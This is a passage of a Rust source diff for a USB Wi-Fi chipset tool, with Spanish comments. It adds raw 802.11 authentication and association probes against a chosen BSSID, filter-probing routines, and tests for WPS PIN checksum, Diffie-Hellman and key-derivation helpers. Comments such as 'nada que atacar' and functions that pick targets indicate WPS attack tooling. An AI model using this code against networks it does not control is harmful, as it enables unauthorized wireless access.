+        let pkt2 = build_aic_data_packet(&assoc, vif, 0, AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ, TXU_CNTRL_MGMT);
+        match send_aic_data(&h, &pkt2, false) {
+            Ok(_) => println!("AIC_STA_PROBE tx assoc enviado (staid=0)"),
+            Err(e) => println!("AIC_STA_PROBE tx assoc ERR {e}"),
+        }
+        let (mut assoc_resp, mut data_from_ap, mut mgmt2) = (0u32, 0u32, 0u32);
+        let dl2 = Instant::now() + Duration::from_secs(6);
+        while Instant::now() < dl2 {
+            let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                Ok(n) => n, Err(_) => continue,
+            };
+            for (rf, f) in rx_frames(&db, n) {
+                let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                if ft == 0 && rf.a1 == sta {
+                    mgmt2 += 1;
+                    if st == 1 {
+                        assoc_resp += 1;
+                        if assoc_resp <= 3 {
+                            println!("AIC_STA_PROBE assoc_resp hex={}", hex_str(&f[..f.len().min(48)]));
+                        }
+                    }
+                }
+                if ft == 2 && rf.a2 == bssid { data_from_ap += 1; }
+            }
+        }
+        println!("AIC_STA_PROBE_RESULT auth_resp={} mgmt_to_us={} assoc_resp={} mgmt2={} data_ap={}",
+            auth_resp, mgmt_to_us, assoc_resp, mgmt2, data_from_ap);
+        return;
+    }
+
+    // Sonda MM_SET_FILTER (iter.6c WPS): la vif STA fija canal pero no
+    // entrega RX al host; probar candidatos de filtro (structs de 4
+    // bytes bcns/mgmt/data/misc tipo rwnx) hasta que lleguen beacons.
+    // args: aic_sta_filter_probe <freq> <bssid> <ssid_hex>
+    if md == "aic_sta_filter_probe" {
+        let freq: u16 = std::env::args().nth(2).and_then(|s| s.parse().ok()).unwrap_or(2412);
+        let bssid = std::env::args().nth(3).and_then(|s| parse_mac(&s));
+        let ssid_hex = std::env::args().nth(4).unwrap_or_default();
+        let ssid_bytes: Vec<u8> = (0..ssid_hex.len() / 2)
+            .filter_map(|i| u8::from_str_radix(ssid_hex.get(i * 2..i * 2 + 2)?, 16).ok())
+            .collect();
+        let Some(vif) = bring_up(&h, &mut buf) else {
+            println!("ERROR: sin vif STA");
+            std::process::exit(3);
+        };
+        let band: u8 = if freq > 3000 { 1 } else { 0 };
+        let mut params = vec![band, 0u8];
+        params.extend_from_slice(&freq.to_le_bytes());
+        params.extend_from_slice(&freq.to_le_bytes());
+        params.extend_from_slice(&0u16.to_le_bytes());
+        params.extend_from_slice(&[20, 0, 1, 0, 0]);
+        match send_c(&h, &mut buf, "MM_SET_CHANNEL", MM_SET_CHANNEL_REQ, TASK_MM, &params, MM_SET_CHANNEL_REQ + 1, 2000) {
+            Some(p) => println!("AIC_STA_FILTER set_channel status={}", p.first().copied().unwrap_or(255)),
+            None => println!("AIC_STA_FILTER set_channel SIN CFM"),
+        }
+        let mut db = vec![0u8; RX_URB_BUF];
+        let drain_count = |h: &DeviceHandle<Context>, db: &mut [u8], secs: u64| -> (u32, u32, u32) {
+            // (beacons, data_total, mgmt_to_us)
+            let (mut bcns, mut data, mut tous) = (0u32, 0u32, 0u32);
+            let dl = Instant::now() + Duration::from_secs(secs);
+            while Instant::now() < dl {
+                let n = match h.read_bulk(ep_in(), db, Duration::from_millis(300)) {
+                    Ok(n) => n, Err(_) => continue,
+                };
+                for (rf, _f) in rx_frames(db, n) {
+                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                    if ft == 0 && st == 8 { bcns += 1; }
+                    if ft == 2 { data += 1; }
+                    if ft == 0 && rf.a1 == STA_M { tous += 1; }
+                }
+            }
+            (bcns, data, tous)
+        };
+        let (b0, d0, t0) = drain_count(&h, &mut db, 2);
+        println!("AIC_STA_FILTER baseline beacons={} data={} mgmt_to_us={}", b0, d0, t0);
+        let cands: [&[u8]; 4] = [&[1, 1, 1, 1], &[0xFF, 0xFF, 0xFF, 0xFF], &[0x0F, 0, 0, 0], &[0x1F, 0, 0, 0]];
+        let mut best = 0u32;
+        let mut best_idx = -1i32;
+        for (ci, cand) in cands.iter().enumerate() {
+            match send_c(&h, &mut buf, "MM_SET_FILTER", MM_SET_FILTER_REQ, TASK_MM, cand, MM_SET_FILTER_REQ + 1, 1500) {
+                Some(p) => println!("AIC_STA_FILTER cand{} params={:02x?} CFM status={} hex={}",
+                    ci, cand, p.first().copied().unwrap_or(255), hex_str(&p[..p.len().min(16)])),
+                None => println!("AIC_STA_FILTER cand{} SIN CFM", ci),
+            }
+            let (b, d, t) = drain_count(&h, &mut db, 2);
+            println!("AIC_STA_FILTER cand{} beacons={} data={} mgmt_to_us={}", ci, b, d, t);
+            if b > best { best = b; best_idx = ci as i32; }
+        }
+        println!("AIC_STA_FILTER_RESULT base_beacons={} best_cand={} best_beacons={}", b0, best_idx, best);
+        if best > 0 {
+            // Hay entrega RX: probar auth+assoc por la STA en este estado.
+            let sta = STA_M;
+            let auth = build_aic_mgmt_frame(0x00B0, bssid.unwrap_or([0; 6]), sta, bssid.unwrap_or([0; 6]), &[0, 0, 1, 0, 0, 0]);
+            let pkt = build_aic_data_packet(&auth, vif, 0, AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ, TXU_CNTRL_MGMT);
+            let _ = send_aic_data(&h, &pkt, false);
+            std::thread::sleep(Duration::from_millis(200));
+            let assoc = build_aic_assoc_req(bssid.unwrap_or([0; 6]), sta, &ssid_bytes, None);
+            let pkt2 = build_aic_data_packet(&assoc, vif, 0, AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ, TXU_CNTRL_MGMT);
+            let _ = send_aic_data(&h, &pkt2, false);
+            let (mut assoc_seen, mut auth_seen) = (0u32, 0u32);
+            let dl = Instant::now() + Duration::from_secs(5);
+            while Instant::now() < dl {
+                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                    Ok(n) => n, Err(_) => continue,
+                };
+                for (rf, f) in rx_frames(&db, n) {
+                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                    if ft == 0 && rf.a1 == sta && st == 11 { auth_seen += 1; }
+                    if ft == 0 && rf.a1 == sta && st == 1 {
+                        assoc_seen += 1;
+                        if f.len() >= 28 {
+                            println!("AIC_STA_FILTER assoc_resp status={}", u16::from_le_bytes([f[26], f[27]]));
+                        }
+                    }
+                }
+            }
+            println!("AIC_STA_FILTER auth+assoc tras filtro: auth_resp={} assoc_resp={}", auth_seen, assoc_seen);
+        }
+        return;
+    }
+
     // Diagnostico RSN/PMF del AP: lee el RSN IE del beacon/probe response.
     if md == "aic_rsn" {
         let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
@@ -2514,6 +3218,7 @@ mod tests {
         TXU_CNTRL_MGMT, TXU_CNTRL_MGMT_ROBUST, AIC_HWQ_VO, AIC_TXSTATUS_FIXED_RATE,
         AIC_TXSTATUS_NEED_CFM, AIC_RATE_6M_20MHZ, parse_aic_tx_cfm, MON_M,
         rsn_caps, rsn_akms, eapol_key_kind, target_m1_m2_observed, peer_candidate, pick_targets,
+        wps_pin_checksum, dh_pubkey, dh_shared, wps_attr, wps_parse_tlvs, wps_attr_get, wps_kdf,
         rx_frames, urb_packet_at, RX_HRL,
     };
 
@@ -2900,6 +3605,37 @@ mod tests {
         assert_eq!(t, vec![([99; 6], 0)]);
         // sin candidatos ni forzado: nada que atacar
         assert!(pick_targets(&[], None).is_empty());
+    }
+
+    #[test]
+    fn wps_pin_checksum_known_vectors() {
+        // Vectores del algoritmo WPS (hostap wps_pin_checksum).
+        assert_eq!(wps_pin_checksum(1234567), 0);
+        assert_eq!(wps_pin_checksum(1111111), 5);
+    }
+
+    #[test]
+    fn dh_shared_is_symmetric_and_padded() {
+        // mismo secreto por ambos lados (left-pad a 192 como hostap).
+        let pa = num_bigint::BigUint::from(12345u32);
+        let pb = num_bigint::BigUint::from(67891u32);
+        let pub_a = dh_pubkey(&pa);
+        let pub_b = dh_pubkey(&pb);
+        assert_eq!(dh_shared(&pub_b, &pa), dh_shared(&pub_a, &pb));
+        assert_eq!(pub_a.len(), 192);
+    }
+
+    #[test]
+    fn wps_tlv_roundtrip_and_kdf_len() {
+        let mut v = wps_attr(0x104A, &0x0010u16.to_be_bytes());
+        v.extend_from_slice(&wps_attr(0x1022, &[1]));
+        let parsed = wps_parse_tlvs(&v);
+        assert_eq!(parsed.len(), 2);
+        assert_eq!(wps_attr_get(&parsed, 0x104A), Some(&[0x00, 0x10][..]));
+        assert_eq!(wps_attr_get(&parsed, 0x1022), Some(&[1u8][..]));
+        let k = wps_kdf(&[7u8; 32], b"Wi-Fi Easy and Secure Key Derivation", 80);
+        assert_eq!(k.len(), 80);
+        assert_eq!(k, wps_kdf(&[7u8; 32], b"Wi-Fi Easy and Secure Key Derivation", 80));
     }
 
     #[test]
